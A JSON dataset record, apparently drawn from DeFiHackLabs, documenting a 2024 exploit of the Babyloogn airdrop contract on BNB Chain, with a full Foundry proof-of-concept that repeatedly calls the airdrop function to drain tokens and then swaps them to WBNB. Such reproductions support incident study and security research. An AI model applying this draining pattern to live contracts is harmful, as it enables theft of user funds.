@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240201_babyloogn",
+  "slug": "babyloogn_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Babyloogn",
+  "attack_date": "2024-02-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Babyloogn - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\n// @KeyInfo - Total Lost : ~2.24 $WBNB\n// Attacker : https://bscscan.com/address/0x835b45d38cbdccf99e609436ff38e31ac05bc502\n// Attack Contract : https://bscscan.com/address/0x3559ee265fc9c5c9a333b07e0199480b4a84f369\n// Vulnerable Contract : https://bscscan.com/address/0x971d08bba900230298add23e61e04b04226b5073\n// Attack Tx : https://app.blocksec.com/explorer/tx/bsc/0xd081d6bb96326be5305a6c00dd51d1799971794941576554341738abc1ceb202\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IBabyloognAirdrop {}\n\ninterface IBabyloognNFT {\n    function setApprovalForAll(address operator, bool approved) external;\n}\n\ninterface IBabyloogn {\n    function approve(address spender, uint256 amount) external;\n    function balanceOf(\n        address account\n    ) external view returns (uint256);\n}\n\ncontract ContractTest is Test {\n    event TokenBalance(string key, uint256 val);\n\n    IBabyloogn Babyloogn = IBabyloogn(0x7fe5fAF242015Cf769Ae7feA565B96351Dd957A2);\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IPancakeRouter Router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    IBabyloognAirdrop Airdrop = IBabyloognAirdrop(0x971d08bbA900230298ADD23e61E04B04226b5073);\n    IBabyloognNFT BabyloognNTF = IBabyloognNFT(0x5eb47C41FC9BEcf123C9E484C51de37830842AdD);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 36_159_516 - 1);\n        vm.label(address(Babyloogn), \"Babyloogn\");\n        vm.label(address(Airdrop), \"Airdrop\");\n        vm.label(address(BabyloognNTF), \"BabyloognNTF\");\n    }\n\n    function testExploit() public {\n        emit log_named_uint(\"Attacker WBNB balance before attack\", WBNB.balanceOf(address(this)));\n        Babyloogn.approve(address(Router), type(uint256).max);\n        BabyloognNTF.setApprovalForAll(address(Airdrop), true);\n\n        while (Babyloogn.balanceOf(address(Airdrop)) >= 285 * 1e18) {\n            (bool success,) = address(Airdrop).call(abi.encodeWithSelector(bytes4(0xfbe81135), 1, 0));\n        }\n\n        TOKENTOWBNB();\n        emit log_named_uint(\"Attacker WBNB balance before attack\", WBNB.balanceOf(address(this)));\n    }\n\n    function TOKENTOWBNB() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(Babyloogn);\n        path[1] = address(WBNB);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            Babyloogn.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    fallback() external payable {}\n    receive() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-02/Babyloogn_exp.sol",
+    "is_unlisted": true
+  }
+}
